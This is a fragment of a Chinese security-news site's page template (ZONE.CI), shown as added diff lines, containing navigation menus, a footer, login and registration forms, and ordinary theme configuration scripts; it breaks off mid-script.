+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tech/website/"><i class="建站"></i><span class="font-text">建站</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tech/sysnet/"><i class="系统网络"></i><span class="font-text">系统网络</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tech/database/"><i class="数据库"></i><span class="font-text">数据库</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tech/other/"><i class="技术杂谈"></i><span class="font-text">技术杂谈</span></a></li>
+           <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/WordPress/Plugins/"><i class="zm zm-adminplugins"></i><span class="font-text">Plugins</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/WordPress/WordPress/"><i class="zm zm-wordpress1"></i><span class="font-text">WordPress</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/WordPress/Themes/"><i class="zm zm-alityzm zm-ality"></i><span class="font-text">Themes</span></a></li>
+           <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/category/Webqianduan/"><i class="be be-skyatlas"></i><span class="font-text">Web前端</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/category/shiyongjiqiao/"><i class="be be-skyatlas"></i><span class="font-text">实用技巧</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/category/shiwenduanzi/"><i class="be be-skyatlas"></i><span class="font-text"> 识文断字</span></a></li>
+           <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tao/taoke/"><i class="be be-skyatlas"></i><span class="font-text">淘宝商品</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tao/jingdong/"><i class="be be-skyatlas"></i><span class="font-text">京东商品</span></a></li>
+          <li class="menu-item menu-item-type-custom menu-item-object-custom menu-item-10855">
+<a href="/tao/pinduoduo/"><i class="be be-skyatlas"></i><span class="font-text">拼多多商品</span></a></li>
+          </ul>
+       </div>
+       <div class="clear"></div>
+      </aside>
+      <aside id="php_text-6" class="widget php_text" data-aos="fade-in">
+       <div class="textwidget widget-text">
+        <div class="about-me-img">
+         <div class="myimg">
+          <div class="myqr"> 
+              <img src="/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" />
+            <p>ZONE.CI 全球网</p>
+           <img src="//security.zone.ci/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" />
+           <p>ZONE.CI 全球网</p>
+          </div>
+         </div>
+         <div class="myimg">
+          <div class="myqr"> 
+           <img src="//security.zone.ci/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" />
+           <p>ZONE.CI 全球网</p>
+          </div>
+         </div>
+         <div class="myimg"> 
+          <a href="https://weibo.com/zoneci/" target="_blank">
+           <div class="myqr"> 
+            <img src="//security.zone.ci/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" />
+            <p>ZONE.CI 全球网</p>
+           </div> </a>
+         </div>
+        </div>
+       </div>
+       <div class="clear"></div>
+      </aside>
+      <aside id="php_text-5" class="widget php_text" data-aos="fade-in">
+       <h3 class="widget-title bkx da"><span class="s-icon"></span><span class="title-i"><span></span><span></span><span></span><span></span></span>本站简介</h3>
+       <div class="textwidget widget-text">
+         ZONE.CI 全球网 - 安全领域涉猎者-乌云独行地带。
+       </div>
+       <div class="clear"></div>
+      </aside>
+      <div class="clear"></div>
+     </div>
+    </div>
+   </div>
+   <footer id="colophon" class="site-footer bgt" role="contentinfo">
+    <div class="site-info">
+     <div class="site-copyright">
+      <p style="text-align: center;background-color: #333333; color: #ffffff;">Copyright &copy;&nbsp; ZONE.CI 全球网&nbsp; 版权所有<span style="color: #808080;background-color: #333333; color: #ffffff;"> | 联系邮箱：<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="c596acaeac9faaaba085b5b7aab1aaabeba8a0">[email&#160;protected]</a></span><br /><span style="color: #808080;"></p><a href="http://www.beian.miit.gov.cn/" target="_blank" rel="nofollow" >鄂ICP备11018888号</a>|</span> 由</a><a href="https://www.zone.ci/" target="_blank" rel="external nofollow noopener"> ZONE.CI 全球网 - 安全领域涉猎者-乌云独行地带&nbsp;</a>二次开发驱动</p>
+      <p style="text-align: center;"><a href="//www.zone.ci/" target="_blank" rel="noopener">全球探测系统</a></p>
+     </div>
+     <div class="add-info">
+      <div class="clear"></div>
+     </div>
+    </div>
+   </footer>
+   <div class="login-overlay" id="login-layer">
+    <div id="login">
+     <div id="login-tab" class="fadeInDown animated da bk">
+      <div class="login-tab-product sign da">
+
+  <!--未登录S-->
+<!--
+<h2 class="login-tab-hd"> <span class="login-tab-hd-con"><a href="javascript:" not="not">登录</a></span> 
+<span class="login-tab-hd-con"><a href="javascript:" not="not">注册</a></span>   
+<span class="login-tab-hd-con"><a href="javascript:" not="not">找回密码</a></span> </h2>
+-->
+<div class="login-tab-bd login-dom-display">
+        <div class="login-tab-bd-con login-current">
+         <div id="tab1_login" class="tab_content_login">
+          <form class="form1" autocomplete="off" method="post" action="/e/member/doaction.php">
+           <div class="zml-status"></div>
+           <div class="zml-username">
+            <div class="zml-username-input zml-ico"> 
+             <input class="input-control dah bk" type="text" name="username" placeholder="用户名" onfocus="this.placeholder=''" onblur="this.placeholder='用户名'" tabindex="1" />
+            </div>
+           </div>
+           <div class="zml-password">
+            <div class="zml-password-label pass-input">
+             <div class="togglepass">
+              <i class="be be-eye"></i>
+             </div>
+            </div>
+            <div class="zml-password-input zml-ico"> 
+             <input class="login-pass input-control dah bk" type="password" name="password" placeholder="密码" onfocus="this.placeholder=''" onblur="this.placeholder='密码'" autocomplete="off" tabindex="2" />
+            </div>
+           </div>
+           <div class="login-form">
+            <div class="clear"></div>
+            <div id="beginlogin-box" class="beginlogin-box">
+             <div class="beginlogin-main">
+        <div class="social-t">
+            【<a href="/e/member/register/index.php?tobind=0&amp;groupid=1" title="注册" target="_blank">注册</a>】【<a href="/e/member/GetPassword/" title="忘记密码" target="_blank">忘记密码</a>】
+              </div>
+              <i id="qqbtn" class="soc beginlogin-qq-a ms da be be-qq"></i>
+              <script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script><script type="text/javascript">var btn = document.getElementById("qqbtn"); btn.onclick = function () {window.open("/e/memberconnect/?apptype=qq")}</script>
+               <!--   <i id="sinabtn" class="soc beginlogin-weibo-a ms da be be-stsina"></i>
+                <script type="text/javascript">var btn = document.getElementById("sinabtn"); btn.onclick = function () {window.open("新浪登录地址")}</script>
+             --></div>
+            </div>
+           </div>
+           <div class="zml-submit">
+            <div class="zml-submit-button"> 
+             <input type="submit" name="Submit" class="button-primary" value="登录" tabindex="15" /> 
+        <input type=hidden name=enews value=login>
+	<input name="tobind" type="hidden" id="tobind" value="0">
+            </div>
+            <div class="rememberme pretty success"> 
+             <input type="checkbox" name="rememberme" value="forever" checked="" /> 
+             <label for="rememberme" type="checkbox"> <i class="mdi" data-icon=""></i> <em>记住我的登录信息</em> </label>
+            </div>
+           </div>
+          </form>
+         </div>
+        </div>
+ <div class="login-tab-bd-con">
+         <div id="tab2_login" class="tab_content_login">
+          <div class="zml-register"> 
+<form class="form2" method="post" action="/e/member/doaction.php" > 
+<input type="hidden" name="enews" value="register">
+            <div>
+             <div class="zml-status"></div>
+             <div class="zml-username zml-ico"> 
+              <label> <input type="text" name="username" class="input-control dah bk" size="20"  placeholder="用户名*"  /> </label>
+             </div>
+             <div class="zml-email zml-ico"> 
+              <label> <input type="text" name="email" class="input-control dah bk" size="25" placeholder="邮箱 *" /> </label>
+             </div>
+             <div class="pass-input zml-ico">
+              <div class="togglepass">
+               <i class="be be-eye"></i>
+              </div> 
+              <input class="user_pwd1 input dah bk" type="password" size="25" value="" name="password" placeholder="密码(至少6位)"  />
+             </div>
+             <div class="pass-input zml-ico">
+              <div class="togglepass">
+               <i class="be be-eye"></i>
+              </div> 
+              <input class="user_pwd2 input dah bk" type="password" size="25" value="" name="repassword"  placeholder="重复密码"  />
+             </div> 
+            
+             <div class="clear"></div>
+             <div id="beginlogin-box" class="beginlogin-box">
+              <div class="beginlogin-main">
+               <div class="social-t">
+                社交登录
+               </div>
+               <i id="qqbtn" class="soc beginlogin-qq-a ms da be be-qq"></i>
+              <!-- <script type="text/javascript">var btn = document.getElementById("qqbtn"); btn.onclick = function () {window.open("/e/memberconnect/?apptype=qq")}</script>-->
+               
+              </div>
+             </div>
+             <div class="submit zml-submit-button">
+              <input type="submit" name="submit" class="button-primary" value="注册" />
+             </div>
+             <div class="zml-register-tip">
+              注册信息通过邮箱发给您
+             </div>
+            </div>
+           </form>
+          </div>
+         </div>
+        </div>
+        <div class="login-tab-bd-con">
+         <div id="tab3_login" class="tab_content_login">
+          <form name="GetPassForm" method="POST" class="am-form" action="/e/member/doaction.php">
+ <div class="zml-remember-email">
+              <label> <input type="text" name="username" class="input-control dah bk" size="20" tabindex="1" required="required" placeholder="用户名*" onfocus="this.placeholder=''" onblur="this.placeholder='用户名*'" /> </label>
+             </div>
+           <div class="zml-remember-email">
+             输入电子邮件 
+            <input type="text" name="email" class="input-control remember dah bk" value="" onfocus="if(this.value == ''){this.value = '';}" onblur="if(this.value == ''){this.value = ''}" tabindex="1" />
+            <div class="clear"></div>
+           </div>
+           <div class="zml-submit-button"> 
+            <input type="submit" tabindex="15" value="获取新密码" class="button-primary" /> 
+
+           </div>
+           <div class="zml-register-tip">
+            重置密码链接通过邮箱发送给您
+           </div>
+          </form>
+         </div>
+        </div>
+       </div>
+      </div>
+     </div>
+    </div>
+   </div>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+   <ul id="scroll" class="bgt fds">
+    <li class="toc-scroll toc-no"><a class="toc-button fo ms"><i class="be be-sort"></i></a>
+     <div class="toc-prompt">
+      <div class="toc-arrow">
+       目录
+       <i class="be be-playarrow"></i>
+      </div>
+     </div></li>
+    <li><a class="scroll-h ms fo"><i class="be be-arrowup"></i></a></li>
+    <li><a class="scroll-c fo"><i class="be be-speechbubble"></i></a></li>
+    <li><a class="scroll-b ms fo"><i class="be be-arrowdown"></i></a></li>
+    <ul class="night-day bgt">
+     <li><span class="night-main"><a class="m-night fo ms"><span class="m-moon"><span></span></span></a></span></li>
+     <li><a class="m-day fo ms"><i class="be be-loader"></i></a></li>
+    </ul>
+    <li class="qqonline">
+     <div class="online bgt"> 
+      <a class="ms fo"><i class="be be-qq"></i></a>
+     </div>
+     <div class="qqonline-box qq-b bgt">
+      <div class="qqonline-main yy bk">
+       <div class="tcb-qq">
+        <div></div>
+        <div></div>
+        <div></div>
+        <div></div>
+        <div></div>
+       </div>
+       <h4 class="qq-name">ZONE.CI 全球网</h4>
+       <div class="nline-qq">
+        <div class="qq-wpa qq-wpa-go">
+         <textarea cols="1" rows="1" id="qq-id" class="da">安全领域涉猎者-乌云独行地带</textarea> 
+         <script type="text/javascript">function copyUrlqq() {var Urlqq=document.getElementById("qq-id");Urlqq.select();document.execCommand("Copy");alert("QQ号已复制，可粘贴到QQ中添加我为好友！");}</script> 
+         <!--<a href="https://wpa.qq.com/msgrd?v=3&amp;uin=10010&amp;site=qq&amp;menu=yes" onclick="copyUrlqq()" title="QQ在线咨询" target="_blank" rel="external nofollow"><i class="be be-qq ms">
+</i><span class="qq-wpa-t">QQ在线咨询</span></a>-->
+        </div>
+       </div>
+       <div class="nline-wiexin">
+        <h4 class="wx-name"></h4> 
+        <img title="微信" alt="微信" src="/zone_ci_images/zone.ci.png" />
+       </div>
+       <div class="tcb-qq">
+        <div></div>
+        <div></div>
+        <div></div>
+        <div></div>
+        <div></div>
+       </div>
+      </div>
+      <div class="arrow-right"></div>
+     </div></li>
+    <li class="qrshow"> <a class="qrurl ms fo"><i class="be be-qr-code"></i></a> 
+<span class="qrurl-box yy bk fd"> <img id="qrious" /> 
+<span class="logo-qr"><img src="/zone_ci_images/zone.ci.png" alt="ZONE.CI 全球网" /></span>
+<p>ZONE.CI 全球网公众号</p> <span class="arrow-right"></span> </span></li>
+   </ul>
+  </div> 
+
+
+
+<script type="text/javascript" id="superfish-js-after">var fallwidth = {fall_width: 190}</script>
+
+    <script type="text/javascript" id="be_script-js-after">var host = {"site":"https://zone.ci"}; var plt =  {"time":"60"}; 
+var copiedurl = {"copied":"u5df2u590du5236"}; var copiedlink = {"copylink":"u590du5236u94feu63a5"};</script> 
+  <script type="text/javascript" id="ajax-content-js-after">var ajax_content = {"ajax_url":"//#/"};</script> 
+  <script type="text/javascript" id="owl-js-after">var Timeout = {"owl_time":"4000"}; var gridcarousel = {"grid_carousel_f":"4"}; var flexiselitems = {"flexisel_f":"6"};</script> 
+
+  <script type="text/javascript" id="ajax_tab-js-after">var ajax_tab = {"ajax_url":"//#/"}; var cms_tabs = {"ajaxurl":"https://zone.ci/wp-admin7/"};</script> 
+  <script type="text/javascript" id="social-share-js-before">var beshare_opt="|https%3A%2F%2Fzone.ci%2Fwp-content%2Fthemes%2Fbegin|0|https%3A%2F%2Fzone.ci%2Fwp-admin8%2Fadmin-ajax.php|12121";
+var be_beshare_donate_html='<div class="tab-navs"><div class="share-tab-nav-item item-alipay current da"><i class="cx cx-alipay"></i><span class="bgt">支付宝</span></div><div class="share-tab-nav-item item-weixin da"><i class="cx cx-weixin"></i><span class="bgt">微信</span></div></div><div class="share-tab-conts"><div class="share-tab-cont current"><div class="give-qr"><img defer src="/skin/zone_ci/picture/wx.png" alt="支付宝二维码"></div><p>支付宝扫描二维码打赏作者</p></div><div class="share-tab-cont"><div class="give-qr"><img defer src="/skin/zone_ci/picture/wx.png" alt="微信二维码"></div><p>微信扫描二维码打赏作者</p></div></div>';var be_share_html='<div class="be-share-list" data-cover="https://wx2.sinaimg.cn/large/0086QeOHly1h04tasjfj2j30ic0azdg9.jpg"><a class="share-logo ico-weixin bk" data-cmd="weixin" title="分享到微信" rel="external nofollow"></a><a class="sha
